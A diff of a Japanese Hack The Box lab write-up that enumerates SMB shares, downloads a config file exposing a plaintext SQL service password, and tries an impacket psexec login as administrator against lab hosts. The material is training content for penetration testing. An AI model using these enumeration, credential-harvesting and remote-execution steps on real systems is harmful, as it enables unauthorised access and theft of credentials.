@@ -69,51 +69,53 @@ Host script results:
 
 ## Access
 
-
-MySQLに繋いでみる。
-```text
-$mysql -u root -h 10.129.182.210
-```
-
-
 SMBに繋いでみる。
+フォルダ名が末尾$だと、管理者権限が必要。
+backupsは管理者権限が不要とわかる。
 ```text
-┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient -L 10.129.185.108 
-Enter WORKGROUP\htb-meruneru's password: 
+┌──(kali㉿kali)-[~]
+└─$ smbclient -L 10.129.45.139                                       
+Enter WORKGROUP\kali's password: 
 
-	Sharename       Type      Comment
-	---------       ----      -------
-	ADMIN$          Disk      Remote Admin
-	C$              Disk      Default share
-	IPC$            IPC       Remote IPC
-	WorkShares      Disk     
+        Sharename       Type      Comment
+        ---------       ----      -------
+        ADMIN$          Disk      Remote Admin
+        backups         Disk      
+        C$              Disk      Default share
+        IPC$            IPC       Remote IPC
+tstream_smbXcli_np_destructor: cli_close failed on pipe srvsvc. Error was NT_STATUS_IO_TIMEOUT
+SMB1 disabled -- no workgroup available
+                                          
+┌──(kali㉿kali)-[~]
+└─$ smbclient //10.129.45.139/backups 
+smb: \> dir
+  .                                   D        0  Mon Jan 20 07:20:57 2020
+  ..                                  D        0  Mon Jan 20 07:20:57 2020
+  prod.dtsConfig                     AR      609  Mon Jan 20 07:23:02 2020
 
-┌─[✗]─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient  //10.129.185.108/WorkShares
-Enter WORKGROUP\htb-meruneru's password: 
-Try "help" to get a list of possible commands.
-smb: \> 
-smb: \> ls
-  .                                   D        0  Mon Mar 29 08:22:01 2021
-  ..                                  D        0  Mon Mar 29 08:22:01 2021
-  Amy.J                               D        0  Mon Mar 29 09:08:24 2021
-  James.P                             D        0  Thu Jun  3 08:38:03 2021
-
-smb: \> get Amy.J\worknotes.txt 
-getting file \Amy.J\worknotes.txt of size 94 as Amy.J\worknotes.txt (0.3 KiloBytes/sec) (average 0.3 KiloBytes/sec)
-smb: \> get James.P\flag.txt 
-getting file \James.P\flag.txt of size 32 as James.P\flag.txt (0.1 KiloBytes/sec) (average 0.2 KiloBytes/sec)
-smb: \> 
+                5056511 blocks of size 4096. 2545486 blocks available
+smb: \> get prod.dtsConfig 
 
 ```
 
+
+```text
+┌──(kali㉿kali)-[~]
+└─$ cat prod.dtsConfig                                               
+<DTSConfiguration>
+    <DTSConfigurationHeading>
+        <DTSConfigurationFileInfo GeneratedBy="..." GeneratedFromPackageName="..." GeneratedFromPackageID="..." GeneratedDate="20.1.2019 10:01:34"/>
+    </DTSConfigurationHeading>
+    <Configuration ConfiguredType="Property" Path="\Package.Connections[Destination].Properties[ConnectionString]" ValueType="String">
+        <ConfiguredValue>Data Source=.;Password=M3g4c0rp123;User ID=ARCHETYPE\sql_svc;Initial Catalog=Catalog;Provider=SQLNCLI10.1;Persist Security Info=True;Auto Translate=False;</ConfiguredValue>
+    </Configuration>
+</DTSConfiguration>                                                ```                                                                                                                                     
 #impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
+
 
 ```text
 ┌──(kali㉿kali)-[~/tool/impacket]
 └─$ psexec.py administrator:@10.129.59.146
-                                                       
 ```
 
 ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
